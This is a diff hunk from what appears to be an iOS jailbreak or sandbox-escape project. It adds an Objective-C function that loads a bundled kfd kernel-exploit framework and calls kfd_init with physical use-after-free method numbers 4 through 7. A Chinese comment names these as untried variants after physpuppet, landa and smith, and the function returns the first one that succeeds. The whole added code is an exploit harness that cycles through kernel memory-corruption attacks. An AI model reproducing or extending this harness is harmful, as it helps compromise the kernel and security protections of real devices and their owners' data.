@@ -1350,6 +1350,30 @@ int sbx_ds_main(void)
     return r;
 }
 
+
+// 隔壁包里有四个我们没试过的 kfd puaf 变体：
+//   weightBufs / multicast_bytecopy / badRecovery / dmaFail
+// kfd 的 puaf 枚举是 0=none,1=physpuppet,2=landa,3=smith，所以从 4 开始往后扫。
+int sbx_kfd_sweep(void)
+{
+    NSString *fw = [[[NSBundle mainBundle] privateFrameworksPath]
+                    stringByAppendingPathComponent:@"kfd.framework/kfd"];
+    void *h = dlopen(fw.fileSystemRepresentation, RTLD_LAZY);
+    sbx_log(@"sweep: kfd=%p", h);
+    if (!h) return -1;
+    int (*kinit)(uint64_t, uint64_t, uint64_t, uint64_t) =
+        (int (*)(uint64_t, uint64_t, uint64_t, uint64_t))dlsym(h, "kfd_init");
+    sbx_log(@"sweep: kfd_init=%p", (void *)kinit);
+    if (!kinit) return -2;
+    for (int t = 4; t <= 7; t++) {
+        sbx_log(@"sweep: trying puaf=%d", t);
+        int r = kinit((uint64_t)t, 0, 1, 1);
+        sbx_log(@"sweep: puaf=%d -> %d", t, r);
+        if (r == 0) return t;
+    }
+    return 0;
+}
+
 static int sbx_native_run2(void)
 {
     NSString *fw = [[[NSBundle mainBundle] privateFrameworksPath]
